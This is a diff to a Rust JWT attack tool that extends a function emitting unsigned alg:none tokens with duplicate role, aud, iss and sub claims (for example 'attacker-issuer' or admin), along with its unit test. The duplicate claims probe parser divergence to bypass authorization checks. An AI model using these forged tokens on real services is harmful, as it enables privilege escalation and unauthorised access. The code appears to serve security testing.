@@ -1416,10 +1416,9 @@ pub fn generate_claims_exp_payload(token: &str) -> Result<Vec<String>> {
 ///
 /// Swaps `aud` between string and array forms, injects a wildcard, toggles
 /// `iss`, and type-juggles `sub` — useful against cross-service token reuse
-/// and authorization checks that trust these claims. Also emits a raw
-/// duplicate-key claims body (`"role":"user","role":"admin"`) to probe parser
-/// divergence in the payload segment (mirrors the header-level `dup_key`
-/// attack). Emitted as `alg:none`.
+/// and authorization checks that trust these claims. Also emits raw
+/// duplicate-key claims bodies for role and identity fields to probe parser
+/// divergence in the payload segment. Emitted as `alg:none`.
 pub fn generate_claims_confusion_payload(token: &str) -> Result<Vec<String>> {
     let base = extract_claims_map(token)?;
     let mut payloads = Vec::new();
@@ -1481,22 +1480,25 @@ pub fn generate_claims_confusion_payload(token: &str) -> Result<Vec<String>> {
         payloads.push(none_token_from_claims(&c)?);
     }
 
-    // --- raw duplicate-key claims body ---
-    {
-        let header = json!({ "alg": "none", "typ": "JWT" });
-        let header_b64 =
-            general_purpose::URL_SAFE_NO_PAD.encode(serde_json::to_string(&header)?.as_bytes());
-        let inner = serde_json::to_string(&serde_json::Value::Object(base.clone()))?;
-        let dup = if base.is_empty() {
-            r#"{"role":"user","role":"admin"}"#.to_string()
-        } else {
-            // Strip the trailing '}' and append duplicate role keys.
-            format!(
-                "{},\"role\":\"user\",\"role\":\"admin\"}}",
-                &inner[..inner.len() - 1]
-            )
-        };
-        let claims_b64 = general_purpose::URL_SAFE_NO_PAD.encode(dup.as_bytes());
+    // --- duplicate-key claims bodies ---
+    let header = json!({ "alg": "none", "typ": "JWT" });
+    let header_b64 =
+        general_purpose::URL_SAFE_NO_PAD.encode(serde_json::to_string(&header)?.as_bytes());
+    let inner = serde_json::to_string(&serde_json::Value::Object(base.clone()))?;
+    let prefix = &inner[..inner.len() - 1];
+    let separator = if base.is_empty() { "" } else { "," };
+    for (claim, first, second) in [
+        ("role", json!("user"), json!("admin")),
+        ("aud", json!("service-a"), json!("service-b")),
+        ("iss", json!("trusted-issuer"), json!("attacker-issuer")),
+        ("sub", json!("user"), json!("admin")),
+    ] {
+        let claim_json = serde_json::to_string(claim)?;
+        let first_json = serde_json::to_string(&first)?;
+        let second_json = serde_json::to_string(&second)?;
+        let raw_claims =
+            format!("{prefix}{separator}{claim_json}:{first_json},{claim_json}:{second_json}}}");
+        let claims_b64 = general_purpose::URL_SAFE_NO_PAD.encode(raw_claims.as_bytes());
         payloads.push(format!("{header_b64}.{claims_b64}"));
     }
 
@@ -3084,14 +3086,19 @@ mod tests {
     #[test]
     fn test_claims_confusion_emits_duplicate_role_key_body() {
         let payloads = generate_claims_confusion_payload(DUMMY_TOKEN).expect("confusion ok");
-        // The raw duplicate-key body decodes to text with two "role" keys.
-        let dup = payloads.iter().any(|p| {
-            let claims_b64 = p.split('.').nth(1).unwrap();
-            let bytes = URL_SAFE_NO_PAD.decode(claims_b64).unwrap();
-            let s = String::from_utf8(bytes).unwrap();
-            s.matches("\"role\"").count() >= 2
-        });
-        assert!(dup, "expected a duplicate role-key claims body");
+        for claim in ["role", "aud", "iss", "sub"] {
+            assert!(
+                payloads.iter().any(|p| {
+                    let claims_b64 = p.split('.').nth(1).unwrap();
+                    let bytes = URL_SAFE_NO_PAD.decode(claims_b64).unwrap();
+                    let raw = String::from_utf8(bytes).unwrap();
+                    let marker = format!("\"{claim}\"");
+                    serde_json::from_str::<Value>(&raw).is_ok()
+                        && raw.matches(marker.as_str()).count() >= 2
+                }),
+                "expected duplicate {claim} claim keys"
+            );
+        }
         // sub type-juggling produces a null sub variant.
         let null_sub = payloads
             .iter()
